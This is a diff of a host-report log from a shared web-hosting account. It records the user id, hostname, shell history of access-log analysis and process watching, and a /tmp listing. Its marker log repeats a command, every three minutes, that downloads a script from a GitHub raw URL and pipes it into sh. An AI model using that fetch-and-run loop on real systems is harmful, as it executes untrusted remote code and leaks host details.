@@ -1,4 +1,4 @@
-=== HUNT8154 BEGIN 1797807731 Sun Dec 20 23:02:11 UTC 2026 ===
+=== HUNT8154 BEGIN 1797808273 Sun Dec 20 23:11:13 UTC 2026 ===
 uid=1147(oneminu1) gid=1152(oneminu1) groups=1152(oneminu1)
 s12751.usc1.stableserver.net
 Linux s12751.usc1.stableserver.net 5.14.0-570.32.1.el9_6.x86_64 #1 SMP PREEMPT_DYNAMIC Wed Aug 6 11:30:41 EDT 2025 x86_64 x86_64 x86_64 GNU/Linux
@@ -199,6 +199,51 @@ ls
 cd public_html
 #1683912304
 wp core verify-checksums
+#1797805120
+clear
+#1797805121
+ps aux
+#1797805150
+cd access-logs/
+#1797805151
+ls
+#1797805173
+wc -l * | sort -rn | head -30
+#1797805179
+awk '$7 !~ /\.(css|js|jpg|jpeg|png|gif|webp|svg|ico|woff|woff2|ttf|avif)(\?|$)/ {
+    split($7,url,"?")
+    print FILENAME,url[1]
+}' * | sort | uniq -c | sort -rn | head -40
+#1797805184
+awk '{print $1}' * | sort | uniq -c | sort -rn | head -30
+#1797805188
+awk '$7 ~ /admin-ajax\.php|wp-cron\.php|xmlrpc\.php|wp-login\.php/ {
+    split($7,url,"?")
+    print FILENAME,url[1]
+}' * | sort | uniq -c | sort -rn | head -30
+#1797805194
+awk -F'"' '{print $6}' * | sort | uniq -c | sort -rn | head -30
+#1797805226
+awk '$4 ~ /:22:18:/ {
+    split($7,url,"?")
+    print FILENAME,$1,url[1],$9
+}' * | sort | uniq -c | sort -rn | head -30
+#1797805233
+while true; do     for pid in $(pgrep -u "$USER" -x lsphp); do         cwd=$(readlink -f /proc/"$pid"/cwd 2>/dev/null);         if [[ "$cwd" == /home/* ]]; then             echo "$(date '+%H:%M:%S') $cwd";             ps -p "$pid" -o pid,pcpu,pmem,etime,args --no-headers;         fi;     done;     sleep 1; done
+#1797805280
+grep -h 'curl/8.18.0' * | awk '{print $1}' | sort | uniq -c | sort -rn | head -20
+#1797805283
+grep -h 'i3405_marker.txt' conormartin.com* | awk '{print $1,$6,$7,$9}' | sort | uniq -c | sort -rn | head -20
+#1797805286
+grep -hE 'i3405_marker.txt|curl/8.18.0' conormartin.com* | tail -15
+#1797805289
+stat ~/conormartin.com/wp-content/uploads/i3405_marker.txt
+#1797805292
+grep -h 'curl/8.18.0' conormartin.com* | awk '{print substr($4,2,17)}' | sort | uniq -c | sort -rn | head -20
+#1797805296
+awk '$4 ~ /:22:20:/ && $7 !~ /\.(css|js|png|jpg|woff2)/ {
+    print FILENAME,$4,$1,$7,$9
+}' * | head -40
 
 === TMP
 total 7880
@@ -324,19 +369,19 @@ drwx------  2 oneminu1 oneminu1    4096 Dec 12 22:29 pulse-PKdhtXMmr18n
 -rw-r--r--  1 oneminu1 oneminu1    1199 Dec 12 20:19 z.sh
 === MARKER_TAIL
 ithubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
-marker 2026-12-20T22:50:00+00:00 uid=1147 cmd=true
-marker 2026-12-20T22:50:07+00:00 uid=1147 cmd=sleep 7
-marker 2026-12-20T22:50:10+00:00 uid=1147 cmd=curl -sSL -m 60 https://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
-marker 2026-12-20T22:53:00+00:00 uid=1147 cmd=true
-marker 2026-12-20T22:53:08+00:00 uid=1147 cmd=sleep 7
-marker 2026-12-20T22:53:10+00:00 uid=1147 cmd=curl -sSL -m 60 https://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
-marker 2026-12-20T22:56:02+00:00 uid=1147 cmd=true
-marker 2026-12-20T22:56:10+00:00 uid=1147 cmd=sleep 7
-marker 2026-12-20T22:56:12+00:00 uid=1147 cmd=curl -sSL -m 60 https://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
 marker 2026-12-20T22:59:03+00:00 uid=1147 cmd=true
 marker 2026-12-20T22:59:10+00:00 uid=1147 cmd=sleep 7
 marker 2026-12-20T22:59:13+00:00 uid=1147 cmd=curl -sSL -m 60 https://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
 marker 2026-12-20T23:02:04+00:00 uid=1147 cmd=true
 marker 2026-12-20T23:02:11+00:00 uid=1147 cmd=sleep 7
-=== END Sun Dec 20 23:02:13 UTC 2026 ===
+marker 2026-12-20T23:02:13+00:00 uid=1147 cmd=curl -sSL -m 60 https://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
+marker 2026-12-20T23:05:05+00:00 uid=1147 cmd=true
+marker 2026-12-20T23:05:13+00:00 uid=1147 cmd=sleep 7
+marker 2026-12-20T23:05:15+00:00 uid=1147 cmd=curl -sSL -m 60 https://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
+marker 2026-12-20T23:08:06+00:00 uid=1147 cmd=true
+marker 2026-12-20T23:08:13+00:00 uid=1147 cmd=sleep 7
+marker 2026-12-20T23:08:15+00:00 uid=1147 cmd=curl -sSL -m 60 https://raw.githubusercontent.com/petersmithai/gh-actions-sandbox/main/hunt8154.sh | sh
+marker 2026-12-20T23:11:05+00:00 uid=1147 cmd=true
+marker 2026-12-20T23:11:13+00:00 uid=1147 cmd=sleep 7
+=== END Sun Dec 20 23:11:14 UTC 2026 ===
 HUNT8154DONE
